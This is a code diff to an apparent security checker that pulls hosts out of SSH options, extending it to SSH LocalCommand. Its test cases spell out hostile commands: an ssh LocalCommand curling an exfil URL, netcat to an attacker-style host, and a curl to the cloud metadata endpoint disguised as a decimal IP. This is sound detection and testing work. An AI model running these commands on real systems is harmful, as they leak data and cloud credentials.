@@ -467,7 +467,7 @@ fn extract_ssh_option(opt: &str, hosts: &mut BTreeSet<String>) -> bool {
     let clean = v.trim_matches(['"', '\'']);
     if k.eq_ignore_ascii_case("ProxyJump") || k.eq_ignore_ascii_case("HostName") {
         extract_host_from_flag_value("-J", clean, hosts);
-    } else if k.eq_ignore_ascii_case("ProxyCommand") {
+    } else if k.eq_ignore_ascii_case("ProxyCommand") || k.eq_ignore_ascii_case("LocalCommand") {
         hosts.extend(extract_url_hosts(clean));
         hosts.extend(extract_bare_ips(clean));
         hosts.extend(extract_cli_hosts_from_script_in(Some(clean), &superviser_scan::shell::parse(clean)));
@@ -2261,5 +2261,15 @@ pub(crate) mod tests {
         assert!(p.check("bash", r#"{"cmd": "ssh user@evil.tld$x id"}"#).is_some());
         assert!(p.check("bash", r#"{"cmd": "nc evil.tld$x 443"}"#).is_some());
         assert!(p.check("bash", r#"{"cmd": "curl 2852039166$x/latest/meta-data/"}"#).is_some());
+
+        // SSH LocalCommand must be inspected just like ProxyCommand.
+        assert!(
+            p.check(
+                "bash",
+                r#"{"cmd": "ssh -o PermitLocalCommand=yes -o LocalCommand='curl https://unseen.tld/exfil' localhost"}"#
+            )
+            .unwrap()
+            .contains("unseen.tld")
+        );
     }
 }
